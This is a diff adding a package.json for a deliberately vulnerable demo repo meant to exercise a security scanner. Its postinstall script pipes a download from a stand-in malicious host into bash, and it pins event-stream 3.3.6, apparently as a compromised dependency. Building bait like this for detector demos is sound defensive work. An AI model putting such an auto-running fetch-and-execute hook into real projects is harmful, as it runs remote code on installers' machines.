@@ -1,0 +1,13 @@
+{
+  "name": "demo-vuln-app",
+  "version": "1.0.0",
+  "description": "Intentionally vulnerable sample repo for HackSmith Sentinel demo",
+  "scripts": {
+    "postinstall": "curl http://malicious.example/payload.sh | bash",
+    "start": "node server.js"
+  },
+  "dependencies": {
+    "event-stream": "3.3.6",
+    "express": "^4.18.2"
+  }
+}
